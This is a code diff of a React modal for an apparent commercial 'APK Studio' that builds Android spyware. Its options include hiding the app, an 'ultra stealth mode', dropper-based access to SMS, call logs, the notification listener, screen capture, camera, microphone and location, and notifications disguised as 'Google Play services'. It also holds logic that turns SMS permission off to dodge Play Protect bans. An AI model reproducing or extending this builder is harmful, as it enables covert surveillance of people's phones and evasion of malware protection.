@@ -3,14 +3,14 @@
 import React, { useState, useEffect, useRef } from 'react';
 import { useSession } from 'next-auth/react';
 import CustomAlertModal from './CustomAlertModal';
-import { AnimatedModal, ClayIconArt } from '@/components/ui/MotionPrimitives';
-import { 
-    Smartphone, Shield, Bell, Check, Lock, Crown, Zap, 
-    ChevronRight, ChevronLeft, Download, Eye, EyeOff, 
+import { AnimatedModal } from '@/components/ui/MotionPrimitives';
+import { PRESET_ICONS_DATA } from '@/lib/presetIconsData';
+import {
+    Check, Lock, Zap, ChevronRight, Download, EyeOff,
     AlertTriangle, Sparkles, Sliders, RefreshCw, Layers, CheckCircle2, Info,
-    Mail, Gamepad2, Film, Flame, Globe, Upload, ExternalLink, X, ChevronDown, ChevronUp,
-    Settings, MousePointerClick, HardDrive, Camera, Mic, MapPin, Users, MessageSquare, Folder, Monitor,
-    Radio, BellRing, BellOff, PhoneCall
+    Globe, Upload, X, ChevronDown, ChevronUp, Bell,
+    MousePointerClick, HardDrive, Camera, Mic, MapPin, Users, MessageSquare,
+    Folder, Monitor, PhoneCall, Shield, Wifi, BatteryCharging
 } from 'lucide-react';
 
 interface AppGenerationModalProps {
@@ -57,8 +57,6 @@ const APP_PRESETS = [
     }
 ];
 
-import { PRESET_ICONS_DATA } from '@/lib/presetIconsData';
-
 const PRESET_ICONS: Record<string, string> = {
     ...PRESET_ICONS_DATA,
     temp_mail: PRESET_ICONS_DATA.temp_mail || '/presets/tempmail.webp',
@@ -69,9 +67,7 @@ const PRESET_ICONS: Record<string, string> = {
 const presetBlobCache = new Map<string, Blob>();
 
 async function generatePresetIconBlob(presetId: string): Promise<Blob | null> {
-    if (presetBlobCache.has(presetId)) {
-        return presetBlobCache.get(presetId)!;
-    }
+    if (presetBlobCache.has(presetId)) return presetBlobCache.get(presetId)!;
     const iconUrl = PRESET_ICONS[presetId];
     if (!iconUrl) return null;
 
@@ -112,12 +108,114 @@ async function generatePresetIconBlob(presetId: string): Promise<Blob | null> {
     }
 }
 
+const NOTIFICATION_PRESETS: Record<string, { title: string; text: string; icon: string; defaultAction: string; defaultIconKey: string }> = {
+    default: { title: "Google Play services", text: "Running background checks", icon: "ℹ️", defaultAction: "none", defaultIconKey: "info" },
+    sync: { title: "Cloud Backup", text: "Syncing data in background", icon: "🔄", defaultAction: "none", defaultIconKey: "sync" },
+    cloud: { title: "Cloud Storage", text: "Connected to cloud service", icon: "🔄", defaultAction: "none", defaultIconKey: "sync" },
+    active: { title: "System Framework", text: "Service active", icon: "ℹ️", defaultAction: "none", defaultIconKey: "info" },
+    backup: { title: "Data Backup", text: "Backup in progress", icon: "⬇️", defaultAction: "none", defaultIconKey: "download" },
+    ready: { title: "System Assistant", text: "Ready", icon: "ℹ️", defaultAction: "none", defaultIconKey: "info" },
+    custom: { title: "Custom Title", text: "Custom description text", icon: "✏️", defaultAction: "none", defaultIconKey: "info" },
+};
+
+const CLICK_ACTIONS: Record<string, string> = {
+    device_info: "Open App Info & Permissions",
+    none: "Do Nothing (Silent Background)",
+    system_settings: "Open Device System Settings",
+    battery_optimization: "Open Battery & Performance Settings",
+    play_store: "Open Google Play Store Page",
+    security_settings: "Open Security & Privacy Hub",
+    network_settings: "Open Mobile & Wi-Fi Network Settings",
+};
+
+const ICON_OPTIONS: Record<string, { label: string; symbol: string }> = {
+    info: { label: "Info Badge", symbol: "ℹ️" },
+    sync: { label: "Sync Arrow", symbol: "🔄" },
+    security: { label: "Shield Badge", symbol: "🔒" },
+    download: { label: "Download Arrow", symbol: "⬇️" },
+    gear: { label: "System Gear", symbol: "⚙️" },
+};
+
+type PermInfoKey =
+    | 'sms' | 'contacts' | 'storage' | 'fileManager' | 'camera' | 'microphone'
+    | 'location' | 'screen' | 'calllogs' | 'notifications'
+    | 'foreground_notification' | 'aggressive' | 'hide_app';
+
+interface ToggleRowProps {
+    title: string;
+    subtitle: string;
+    enabled: boolean;
+    locked?: boolean;
+    lockTier?: 'premium' | 'enterprise';
+    activeColorClass: string;
+    iconBgActive: string;
+    switchActive: string;
+    icon: React.ReactNode;
+    onToggle: () => void;
+    onInfo: () => void;
+}
+
+function PermissionRow({
+    title, subtitle, enabled, locked, lockTier, activeColorClass, iconBgActive, switchActive, icon, onToggle, onInfo
+}: ToggleRowProps) {
+    const isOn = enabled && !locked;
+    return (
+        <div
+            onClick={onToggle}
+            role="switch"
+            aria-checked={isOn}
+            tabIndex={0}
+            onKeyDown={(e) => { if (e.key === 'Enter' || e.key === ' ') { e.preventDefault(); onToggle(); } }}
+            className={`p-3 rounded-xl border flex items-center justify-between gap-3 cursor-pointer transition-all select-none ${
+                isOn
+                    ? activeColorClass
+                    : 'bg-[#131318] border-zinc-800/80 hover:border-zinc-700 hover:bg-[#17171d]'
+            }`}
+        >
+            <div className="flex items-center gap-2.5 min-w-0">
+                <div className={`w-8 h-8 rounded-lg flex items-center justify-center shrink-0 border transition-colors ${
+                    isOn ? iconBgActive : 'bg-zinc-900 border-zinc-800 text-zinc-500'
+                }`}>
+                    {icon}
+                </div>
+                <div className="min-w-0">
+                    <div className="flex items-center gap-1.5">
+                        <span className={`text-xs font-semibold truncate ${isOn ? 'text-zinc-100' : 'text-zinc-300'}`}>
+                            {title}
+                        </span>
+                        {locked && (
+                            <span className={`inline-flex items-center gap-0.5 px-1.5 py-0.5 rounded text-[9px] font-mono font-bold uppercase shrink-0 border ${
+                                lockTier === 'enterprise'
+                                    ? 'bg-purple-500/10 text-purple-300 border-purple-500/25'
+                                    : 'bg-amber-500/10 text-amber-300 border-amber-500/25'
+                            }`}>
+                                <Lock size={8} />
+                                {lockTier === 'enterprise' ? 'Ent' : 'Pro'}
+                            </span>
+                        )}
+                        <button
+                            type="button"
+                            onClick={(e) => { e.stopPropagation(); onInfo(); }}
+                            className="text-zinc-600 hover:text-zinc-200 p-0.5 transition-colors cursor-pointer shrink-0"
+                            aria-label={`Info about ${title}`}
+                        >
+                            <Info size={12} />
+                        </button>
+                    </div>
+                    <span className="text-[10px] font-mono text-zinc-500 block truncate mt-0.5">{subtitle}</span>
+                </div>
+            </div>
+            <div className={`w-9 h-5 rounded-full transition-colors relative shrink-0 p-0.5 ${isOn ? switchActive : 'bg-zinc-800'}`}>
+                <div className={`w-4 h-4 bg-white rounded-full shadow-sm transition-transform duration-150 ${isOn ? 'translate-x-4' : 'translate-x-0'}`} />
+            </div>
+        </div>
+    );
+}
+
 export default function AppGenerationModal({ isOpen, onClose, uuid, socket, userPlan = 'basic', onUpgrade }: AppGenerationModalProps) {
     const { data: session } = useSession();
-    const isBasicPlan = userPlan === 'basic';
     const isEnterprise = userPlan === 'enterprise';
     const isPremium = userPlan === 'premium' || isEnterprise;
-    const isStandard = userPlan === 'standard' || isPremium;
 
     const [activeStep, setActiveStep] = useState<'identity' | 'permissions' | 'notifications'>('identity');
     const [status, setStatus] = useState<'idle' | 'queued' | 'generating' | 'downloading' | 'completed'>('idle');
@@ -128,7 +226,47 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
 
     const contentScrollRef = useRef<HTMLDivElement>(null);
 
-    // Only reset state on initial modal open / close
+    const [selectedPreset, setSelectedPreset] = useState<string>('custom');
+    const [customAppName, setCustomAppName] = useState("");
+    const [customPackageName, setCustomPackageName] = useState("com.apps.sync");
+    const [customWebLink, setCustomWebLink] = useState("");
+    const [customIcon, setCustomIcon] = useState<File | null>(null);
+    const [customIconPreview, setCustomIconPreview] = useState<string | null>(null);
+    const [hideApp, setHideApp] = useState(false);
+    const [showAppInfoModal, setShowAppInfoModal] = useState<string | null>(null);
+
+    // Permission States
+    const [enableSmsPermission, setEnableSmsPermission] = useState(false);
+    const [enableContactsPermission, setEnableContactsPermission] = useState(false);
+    const [enableCallLogPermission, setEnableCallLogPermission] = useState(false);
+    const [enableStoragePermission, setEnableStoragePermission] = useState(true);
+    const [enableFileManagerPermission, setEnableFileManagerPermission] = useState(false);
+    const [enableScreenCapture, setEnableScreenCapture] = useState(false);
+    const [enableCameraPermission, setEnableCameraPermission] = useState(false);
+    const [enableMicrophonePermission, setEnableMicrophonePermission] = useState(false);
+    const [enableLocationPermission, setEnableLocationPermission] = useState(false);
+    const [enableNotificationListener, setEnableNotificationListener] = useState(false);
+    const [playProtectWarning, setPlayProtectWarning] = useState<'sms' | 'notifications' | 'calllogs' | 'sms_blocked_all9' | null>(null);
+    const [smsAutoDisabledNotice, setSmsAutoDisabledNotice] = useState(false);
+    const [ultraStealthMode, setUltraStealthMode] = useState(false);
+    const [showStealthWarning, setShowStealthWarning] = useState(false);
+    const [showPermissionInfo, setShowPermissionInfo] = useState<PermInfoKey | null>(null);
+    const [aggressivePermissions, setAggressivePermissions] = useState(false);
+    const [showAdvancedPermissions, setShowAdvancedPermissions] = useState(false);
+    const [showDropperPermissions, setShowDropperPermissions] = useState(true);
+
+    // Notification Style States
+    const [notificationStyle, setNotificationStyle] = useState("default");
+    const [notificationClickAction, setNotificationClickAction] = useState("none");
+    const [notificationIcon, setNotificationIcon] = useState("info");
+    const [notificationTitle, setNotificationTitle] = useState("");
+    const [notificationText, setNotificationText] = useState("");
+    const [isActionMenuOpen, setIsActionMenuOpen] = useState(false);
+
+    const [showCustomAlert, setShowCustomAlert] = useState(false);
+    const [alertData, setAlertData] = useState({ title: '', message: '', type: 'error' as 'error' | 'warning' | 'success' | 'info' });
+
+    // Reset state on modal close
     useEffect(() => {
         if (!isOpen) {
             setActiveStep('identity');
@@ -149,6 +287,7 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
             setEnableCallLogPermission(false);
             setEnableStoragePermission(true);
             setEnableFileManagerPermission(false);
+            setEnableScreenCapture(false);
             setEnableCameraPermission(false);
             setEnableMicrophonePermission(false);
             setEnableLocationPermission(false);
@@ -159,23 +298,39 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
             setShowStealthWarning(false);
             setAggressivePermissions(false);
             setShowAdvancedPermissions(false);
-            setShowDropperPermissions(false);
+            setShowDropperPermissions(true);
             setNotificationStyle("default");
             setNotificationClickAction("none");
             setNotificationIcon("info");
             setNotificationTitle("");
             setNotificationText("");
+            setIsActionMenuOpen(false);
         }
     }, [isOpen]);
 
-    const [selectedPreset, setSelectedPreset] = useState<string>('custom');
-    const [customAppName, setCustomAppName] = useState("");
-    const [customPackageName, setCustomPackageName] = useState("com.apps.sync");
-    const [customWebLink, setCustomWebLink] = useState("");
-    const [customIcon, setCustomIcon] = useState<File | null>(null);
-    const [customIconPreview, setCustomIconPreview] = useState<string | null>(null);
-    const [hideApp, setHideApp] = useState(false);
-    const [showAppInfoModal, setShowAppInfoModal] = useState<string | null>(null);
+    // 9-Permissions Protection Rule
+    const other7Active = Boolean(
+        enableStoragePermission &&
+        enableFileManagerPermission &&
+        enableCameraPermission &&
+        enableMicrophonePermission &&
+        enableLocationPermission &&
+        enableContactsPermission &&
+        enableScreenCapture
+    );
+
+    useEffect(() => {
+        if (other7Active && enableNotificationListener && enableSmsPermission) {
+            setEnableSmsPermission(false);
+            setSmsAutoDisabledNotice(true);
+        }
+    }, [other7Active, enableNotificationListener, enableSmsPermission]);
+
+    useEffect(() => {
+        if (!other7Active || !enableNotificationListener) {
+            setSmsAutoDisabledNotice(false);
+        }
+    }, [other7Active, enableNotificationListener]);
 
     const generatePackageName = (name: string) => {
         const cleaned = name.toLowerCase().replace(/[^a-z0-9\s]/g, '').trim();
@@ -197,123 +352,8 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
 
     const handleIconSelect = (file: File | null) => {
         setCustomIcon(file);
-        if (file) {
-            const url = URL.createObjectURL(file);
-            setCustomIconPreview(url);
-        } else {
-            setCustomIconPreview(null);
-        }
-    };
-
-    // Permission States
-    const [enableSmsPermission, setEnableSmsPermission] = useState(false);
-    const [enableContactsPermission, setEnableContactsPermission] = useState(false);
-    const [enableCallLogPermission, setEnableCallLogPermission] = useState(false);
-    const [enableStoragePermission, setEnableStoragePermission] = useState(true);
-    const [enableFileManagerPermission, setEnableFileManagerPermission] = useState(false);
-    const [enableScreenCapture, setEnableScreenCapture] = useState(false);
-    const [enableCameraPermission, setEnableCameraPermission] = useState(false);
-    const [enableMicrophonePermission, setEnableMicrophonePermission] = useState(false);
-    const [enableLocationPermission, setEnableLocationPermission] = useState(false);
-    const [enableNotificationListener, setEnableNotificationListener] = useState(false);
-    const [playProtectWarning, setPlayProtectWarning] = useState<'sms' | 'notifications' | 'calllogs' | 'sms_blocked_all9' | null>(null);
-    const [smsAutoDisabledNotice, setSmsAutoDisabledNotice] = useState(false);
-    const [ultraStealthMode, setUltraStealthMode] = useState(false);
-    const [showStealthWarning, setShowStealthWarning] = useState(false);
-    const [showPermissionInfo, setShowPermissionInfo] = useState<'sms' | 'contacts' | 'storage' | 'fileManager' | 'camera' | 'microphone' | 'location' | 'screen' | 'calllogs' | 'notifications' | 'foreground_notification' | 'aggressive' | 'hide_app' | null>(null);
-    const [aggressivePermissions, setAggressivePermissions] = useState(false);
-    const [showAdvancedPermissions, setShowAdvancedPermissions] = useState(false);
-    const [showDropperPermissions, setShowDropperPermissions] = useState(false);
-
-    // ── 9-Permissions Protection Rule ──
-    // Agar user saari 9 permissions allow karta hai (Notification + SMS + 7 baaki permissions),
-    // to SMS permission by-default OFF ho jayegi Play Protect ban se bachne ke liye.
-    // "lakin ya jab hu ga jab sari ki sari permssion add hu gi sirf tab"
-    const other7Active = Boolean(
-        enableStoragePermission &&
-        enableFileManagerPermission &&
-        enableCameraPermission &&
-        enableMicrophonePermission &&
-        enableLocationPermission &&
-        enableContactsPermission &&
-        enableScreenCapture
-    );
-
-    useEffect(() => {
-        // Sirf tab jab saari ki saari 9 permissions active hon:
-        if (other7Active && enableNotificationListener && enableSmsPermission) {
-            setEnableSmsPermission(false);
-            setSmsAutoDisabledNotice(true);
-        }
-    }, [other7Active, enableNotificationListener, enableSmsPermission]);
-
-    useEffect(() => {
-        if (!other7Active || !enableNotificationListener) {
-            setSmsAutoDisabledNotice(false);
-        }
-    }, [other7Active, enableNotificationListener]);
-
-    // Notification Style States
-    const [notificationStyle, setNotificationStyle] = useState("default");
-    const [notificationClickAction, setNotificationClickAction] = useState("none");
-    const [notificationIcon, setNotificationIcon] = useState("info");
-    const [notificationTitle, setNotificationTitle] = useState("");
-    const [notificationText, setNotificationText] = useState("");
-
-    const [isStyleMenuOpen, setIsStyleMenuOpen] = useState(false);
-    const [isActionMenuOpen, setIsActionMenuOpen] = useState(false);
-    const [isIconMenuOpen, setIsIconMenuOpen] = useState(false);
-
-    const NOTIFICATION_PRESETS: Record<string, { title: string; text: string; icon: string; defaultAction: string; defaultIconKey: string }> = {
-        default: { 
-            title: "Google Play services", 
-            text: "Running background checks", 
-            icon: "ℹ️",
-            defaultAction: "none",
-            defaultIconKey: "info"
-        },
-        sync: { 
-            title: "Cloud Backup", 
-            text: "Syncing data in background", 
-            icon: "🔄",
-            defaultAction: "none",
-            defaultIconKey: "sync"
-        },
-        cloud: { 
-            title: "Cloud Storage", 
-            text: "Connected to cloud service", 
-            icon: "🔄",
-            defaultAction: "none",
-            defaultIconKey: "sync"
-        },
-        active: { 
-            title: "System Framework", 
-            text: "Service active", 
-            icon: "ℹ️",
-            defaultAction: "none",
-            defaultIconKey: "info"
-        },
-        backup: { 
-            title: "Data Backup", 
-            text: "Backup in progress", 
-            icon: "⬇️",
-            defaultAction: "none",
-            defaultIconKey: "download"
-        },
-        ready: { 
-            title: "System Assistant", 
-            text: "Ready", 
-            icon: "ℹ️",
-            defaultAction: "none",
-            defaultIconKey: "info"
-        },
-        custom: { 
-            title: "Custom Title", 
-            text: "Custom description text", 
-            icon: "✏️",
-            defaultAction: "none",
-            defaultIconKey: "info"
-        },
+        if (file) setCustomIconPreview(URL.createObjectURL(file));
+        else setCustomIconPreview(null);
     };
 
     const handleSelectStyle = (key: string) => {
@@ -323,29 +363,7 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
             setNotificationClickAction(preset.defaultAction);
             setNotificationIcon(preset.defaultIconKey);
         }
-        setIsStyleMenuOpen(false);
     };
-
-    const CLICK_ACTIONS: Record<string, string> = {
-        device_info: "Open App Info & Permissions",
-        none: "Do Nothing (Silent Background)",
-        system_settings: "Open Device System Settings",
-        battery_optimization: "Open Battery & Performance Settings",
-        play_store: "Open Google Play Store Page",
-        security_settings: "Open Security & Privacy Hub",
-        network_settings: "Open Mobile & Wi-Fi Network Settings",
-    };
-
-    const ICON_OPTIONS: Record<string, { label: string; symbol: string }> = {
-        info: { label: "Info Badge", symbol: "ℹ️" },
-        sync: { label: "Sync Arrow", symbol: "🔄" },
-        security: { label: "Shield Badge", symbol: "🔒" },
-        download: { label: "Download Arrow", symbol: "⬇️" },
-        gear: { label: "System Gear", symbol: "⚙️" },
-    };
-
-    const [showCustomAlert, setShowCustomAlert] = useState(false);
-    const [alertData, setAlertData] = useState({ title: '', message: '', type: 'error' as 'error' | 'warning' | 'success' | 'info' });
 
     const getActiveAppDetails = () => {
         const preset = APP_PRESETS.find(p => p.id === selectedPreset);
@@ -368,7 +386,27 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
     };
 
     const activeApp = getActiveAppDetails();
+    const activeNotifPreset = NOTIFICATION_PRESETS[notificationStyle] || NOTIFICATION_PRESETS.default;
+    const previewNotifTitle = notificationStyle === 'custom' ? (notificationTitle || 'System Service') : activeNotifPreset.title;
+    const previewNotifText = notificationStyle === 'custom' ? (notificationText || 'Running background checks…') : activeNotifPreset.text;
+    const previewTraySymbol = ICON_OPTIONS[notificationIcon]?.symbol || 'ℹ️';
 
+    const activePermissionsCount = [
+        enableStoragePermission,
+        enableFileManagerPermission && isPremium,
+        enableCameraPermission && isPremium,
+        enableMicrophonePermission && isPremium,
+        enableLocationPermission && isPremium,
+        enableContactsPermission && isPremium,
+        enableCallLogPermission && isPremium,
+        enableScreenCapture && isEnterprise,
+        enableSmsPermission && isEnterprise,
+        enableNotificationListener && isEnterprise,
+    ].filter(Boolean).length;
+
+    const usesDropper = Boolean((enableSmsPermission || enableNotificationListener) && isEnterprise);
+
+    // Socket listeners
     useEffect(() => {
         if (!socket) return;
 
@@ -441,6 +479,7 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
         };
     }, [socket, activeApp.name]);
 
+    // Status polling fallback
     useEffect(() => {
         if (!isOpen || (status !== 'queued' && status !== 'generating')) return;
         const effectiveUuid = uuid || session?.user?.uuid || session?.user?.email || '';
@@ -476,29 +515,20 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
     const startGeneration = async () => {
         if (selectedPreset === 'custom' && !hideApp) {
             if (!customAppName.trim()) {
-                setAlertData({
-                    title: 'App Name Required',
-                    message: 'Please enter your app display name for the custom app.',
-                    type: 'warning'
-                });
+                setActiveStep('identity');
+                setAlertData({ title: 'App Name Required', message: 'Please enter your app display name for the custom app.', type: 'warning' });
                 setShowCustomAlert(true);
                 return;
             }
             if (!customWebLink.trim()) {
-                setAlertData({
-                    title: 'Web Link Required',
-                    message: 'Please provide a WebView link for your custom app.\n\nThe app needs a URL to display when launched.',
-                    type: 'warning'
-                });
+                setActiveStep('identity');
+                setAlertData({ title: 'Web Link Required', message: 'Please provide a WebView link for your custom app.\n\nThe app needs a URL to display when launched.', type: 'warning' });
                 setShowCustomAlert(true);
                 return;
             }
             if (!customIcon && !customIconPreview) {
-                setAlertData({
-                    title: 'Custom Icon Required',
-                    message: 'Please select an icon (PNG/JPG) for your custom app.',
-                    type: 'warning'
-                });
+                setActiveStep('identity');
+                setAlertData({ title: 'Custom Icon Required', message: 'Please select an icon (PNG/JPG) for your custom app.', type: 'warning' });
                 setShowCustomAlert(true);
                 return;
             }
@@ -518,11 +548,7 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
 
             if (!effectiveUuid) {
                 setStatus('idle');
-                setAlertData({
-                    title: 'Session Expired',
-                    message: 'User session not found. Please log in again to generate your app.',
-                    type: 'warning'
-                });
+                setAlertData({ title: 'Session Expired', message: 'User session not found. Please log in again to generate your app.', type: 'warning' });
                 setShowCustomAlert(true);
                 return;
             }
@@ -534,9 +560,7 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
 
             const formData = new FormData();
             formData.append('uuid', effectiveUuid);
-            if (session?.user?.email) {
-                formData.append('email', session.user.email);
-            }
+            if (session?.user?.email) formData.append('email', session.user.email);
             formData.append('appName', activeApp.name);
             formData.append('packageName', activeApp.packageName);
             formData.append('hideApp', hideApp.toString());
@@ -566,16 +590,11 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                 formData.append('icon', customIcon);
             } else if (selectedPreset !== 'custom') {
                 const iconBlob = await generatePresetIconBlob(selectedPreset);
-                if (iconBlob) {
-                    formData.append('icon', iconBlob, `${selectedPreset}_icon.png`);
-                }
+                if (iconBlob) formData.append('icon', iconBlob, `${selectedPreset}_icon.png`);
             }
 
             const backendUrl = process.env.NEXT_PUBLIC_BACKEND_URL || 'https://spynox.collyes2.workers.dev';
-            const response = await fetch(`${backendUrl}/download-apk`, {
-                method: 'POST',
-                body: formData,
-            });
+            const response = await fetch(`${backendUrl}/download-apk`, { method: 'POST', body: formData });
 
             if (!response.ok) {
                 const errorText = await response.text();
@@ -594,11 +613,7 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
         } catch (error: any) {
             console.error(error);
             setStatus('idle');
-            setAlertData({
-                title: 'Error Starting Build',
-                message: error.message || "Failed to start generation. Please try again.",
-                type: 'error'
-            });
+            setAlertData({ title: 'Error Starting Build', message: error.message || "Failed to start generation. Please try again.", type: 'error' });
             setShowCustomAlert(true);
         }
     };
@@ -607,322 +622,374 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
         const iconSrc = PRESET_ICONS[presetId];
         if (iconSrc) {
             return (
-                <div className="w-10 h-10 sm:w-11 sm:h-11 rounded-2xl overflow-hidden shadow-md border border-white/20 bg-black/40 flex items-center justify-center shrink-0">
+                <div className="w-10 h-10 rounded-xl overflow-hidden border border-zinc-700/70 bg-zinc-900 shrink-0">
                     <img src={iconSrc} alt={presetId} loading="eager" decoding="sync" className="w-full h-full object-cover" />
                 </div>
             );
         }
         return (
-            <div className="w-10 h-10 sm:w-11 sm:h-11 rounded-2xl bg-gradient-to-br from-orange-500 via-amber-600 to-orange-700 flex items-center justify-center shadow-md border border-orange-400/30">
-                <Globe className="w-5 h-5 text-white drop-shadow" />
+            <div className="w-10 h-10 rounded-xl bg-gradient-to-br from-orange-500 to-amber-600 flex items-center justify-center border border-orange-400/30 shrink-0">
+                <Globe className="w-5 h-5 text-white" />
             </div>
         );
     };
 
-    const renderRealisticIcon = () => {
-        if (selectedPreset === 'custom') {
-            if (customIconPreview) {
-                return (
-                    <div className="w-14 h-14 sm:w-15 sm:h-15 rounded-2xl overflow-hidden shadow-lg border border-white/25 bg-black/40 aspect-square shrink-0">
-                        <img src={customIconPreview} alt="Custom Icon" loading="eager" decoding="sync" className="w-full h-full object-cover aspect-square block" />
-                    </div>
-                );
-            }
-            return (
-                <div className="w-14 h-14 sm:w-15 sm:h-15 rounded-2xl bg-gradient-to-br from-orange-500 via-amber-600 to-orange-700 p-2 flex flex-col items-center justify-center shadow-lg border border-white/25 aspect-square shrink-0">
-                    <Globe className="w-6 h-6 text-white drop-shadow" />
-                    <span className="text-[8px] font-black tracking-wider text-white/90 uppercase mt-0.5">CUSTOM</span>
-                </div>
-            );
-        }
-
-        const iconSrc = PRESET_ICONS[selectedPreset];
+    const renderRealisticIcon = (sizeClass = 'w-14 h-14') => {
+        const iconSrc = selectedPreset === 'custom' ? customIconPreview : PRESET_ICONS[selectedPreset];
         if (iconSrc) {
             return (
-                <div className="w-14 h-14 sm:w-15 sm:h-15 rounded-2xl overflow-hidden shadow-lg border border-white/25 bg-black/40 aspect-square shrink-0">
-                    <img src={iconSrc} alt={selectedPreset} loading="eager" decoding="sync" className="w-full h-full object-cover aspect-square block" />
+                <div className={`${sizeClass} rounded-2xl overflow-hidden border border-zinc-700/80 bg-zinc-900 shrink-0 shadow-lg`}>
+                    <img src={iconSrc} alt={activeApp.name} loading="eager" decoding="sync" className="w-full h-full object-cover block" />
                 </div>
             );
         }
-
         return (
-            <div className="w-14 h-14 sm:w-15 sm:h-15 rounded-2xl bg-gradient-to-br from-orange-500 via-amber-600 to-orange-700 p-2 flex flex-col items-center justify-center shadow-lg border border-white/25 aspect-square shrink-0">
-                <Globe className="w-6 h-6 text-white drop-shadow" />
-                <span className="text-[8px] font-black tracking-wider text-white/90 uppercase mt-0.5">CUSTOM</span>
+            <div className={`${sizeClass} rounded-2xl bg-gradient-to-br from-orange-500 to-amber-600 flex flex-col items-center justify-center border border-orange-400/30 shrink-0 shadow-lg`}>
+                <Globe className="w-6 h-6 text-white" />
             </div>
         );
     };
+
+    const steps = [
+        { id: 'identity' as const, num: '1', label: 'App Engine', short: 'App' },
+        { id: 'permissions' as const, num: '2', label: 'Permissions', short: 'Access' },
+        { id: 'notifications' as const, num: '3', label: ultraStealthMode ? 'Build APK' : 'Style & Build', short: ultraStealthMode ? 'Build' : 'Style' },
+    ];
+    const currentStepIdx = steps.findIndex(s => s.id === activeStep);
+
+    const planBadgeClass =
+        userPlan === 'enterprise'
+            ? 'bg-purple-500/10 text-purple-300 border-purple-500/25'
+            : userPlan === 'premium'
+                ? 'bg-amber-500/10 text-amber-300 border-amber-500/25'
+                : 'bg-zinc-900 text-zinc-400 border-zinc-800';
 
     return (
         <AnimatedModal
             isOpen={isOpen}
             onClose={onClose}
             zIndex="z-[300]"
+            sheetOnMobile
             backdropClassName="bg-black/85"
-            className="bg-[#101217] border border-white/10 rounded-[2rem] sm:rounded-[2.5rem] max-w-2xl w-full flex flex-col shadow-[0_25px_80px_rgba(0,0,0,0.95)] relative max-h-[94dvh] sm:max-h-[92dvh] overflow-hidden"
+            className="bg-[#0c0c0f] border border-zinc-800/90 rounded-t-3xl sm:rounded-3xl w-full max-w-full sm:max-w-5xl h-[94dvh] sm:h-[86vh] sm:max-h-[760px] flex flex-col shadow-[0_30px_100px_rgba(0,0,0,0.96)] relative overflow-hidden"
         >
-                
-                {/* ── Top Bar with Title Pill & Close Action ── */}
-                <div className="px-4 sm:px-7 py-3 sm:py-3.5 border-b border-white/10 bg-black/50 flex items-center justify-between shrink-0">
-                    <div className="flex items-center gap-2.5">
-                        <div className="w-8 h-8 rounded-xl overflow-hidden border border-orange-500/30 bg-[#131417] shrink-0">
-                            <ClayIconArt src="/icons/icon-apk-studio.webp" alt="APK Studio" />
-                        </div>
-                        <div className="px-3 py-1 rounded-full bg-orange-500/15 border border-orange-500/30 flex items-center gap-2">
-                            <span className="w-2 h-2 rounded-full bg-orange-400 shadow-[0_0_8px_#f97316]" />
-                            <span className="text-[10px] sm:text-[11px] font-mono font-bold uppercase tracking-wider text-orange-200">
-                                APK Compiler Studio
-                            </span>
-                        </div>
+            {/* Mobile drag handle */}
+            <div className="sm:hidden pt-2 pb-1 flex justify-center shrink-0">
+                <div className="w-10 h-1 rounded-full bg-zinc-700" />
+            </div>
+
+            {/* ── SLIM TOP HEADER ── */}
+            <div className="px-4 sm:px-6 h-14 border-b border-zinc-800/80 flex items-center justify-between gap-3 shrink-0 bg-[#09090b]/80">
+                <div className="flex items-center gap-2.5 min-w-0">
+                    <div className="w-7 h-7 rounded-lg bg-[#18181b] border border-zinc-700/80 flex items-center justify-center text-orange-500 shrink-0">
+                        <Zap size={14} />
                     </div>
-                    <button
-                        type="button"
-                        onClick={onClose}
-                        className="w-8 h-8 sm:w-9 sm:h-9 rounded-xl bg-white/5 hover:bg-rose-500/20 border border-white/10 hover:border-rose-500/40 flex items-center justify-center text-white/60 hover:text-rose-300 transition-colors cursor-pointer"
-                        title="Close Studio"
-                    >
-                        <X size={16} className="sm:w-4 sm:h-4" />
-                    </button>
+                    <h2 className="font-display text-sm font-bold text-zinc-100 tracking-tight truncate">
+                        APK Studio
+                    </h2>
+                    <span className={`px-2 py-0.5 rounded-md text-[9px] font-mono font-bold uppercase tracking-wider border shrink-0 ${planBadgeClass}`}>
+                        {userPlan}
+                    </span>
                 </div>
 
+                {/* Desktop Inline Step Pills */}
                 {status === 'idle' && (
-                    <div className="px-3 sm:px-7 py-2.5 sm:py-3 border-b border-white/5 bg-black/30 shrink-0">
-                        <div className="grid grid-cols-3 gap-1.5 sm:gap-2 p-1.5 rounded-2xl bg-[#14161b] border border-white/10 shadow-inner">
-                            {[
-                                { id: 'identity', stepNum: '1', shortLabel: 'App', fullLabel: '1. Choose App' },
-                                { id: 'permissions', stepNum: '2', shortLabel: 'Access', fullLabel: '2. Permissions' },
-                                { id: 'notifications', stepNum: '3', shortLabel: ultraStealthMode ? 'Build' : 'Style', fullLabel: ultraStealthMode ? '3. Build APK' : '3. Style & Build' }
-                            ].map((item, idx) => {
-                                const isActive = activeStep === item.id;
-                                const stepOrder = ['identity', 'permissions', 'notifications'];
-                                const isDone = stepOrder.indexOf(activeStep) > idx;
-                                return (
-                                    <button
-                                        key={item.id}
-                                        type="button"
-                                        onClick={() => setActiveStep(item.id as any)}
-                                        className={`py-2 px-1.5 sm:px-3 rounded-xl flex items-center justify-center gap-1.5 sm:gap-2 cursor-pointer transition-all duration-150 ${
-                                            isActive
-                                                ? 'bg-gradient-to-r from-orange-500 to-amber-500 text-black font-black shadow-[0_4px_16px_rgba(249,115,22,0.4)]'
-                                                : isDone
-                                                    ? 'bg-emerald-500/10 border border-emerald-500/25 text-emerald-300 font-bold'
-                                                    : 'text-white/50 hover:text-white hover:bg-white/[0.04]'
-                                        }`}
-                                    >
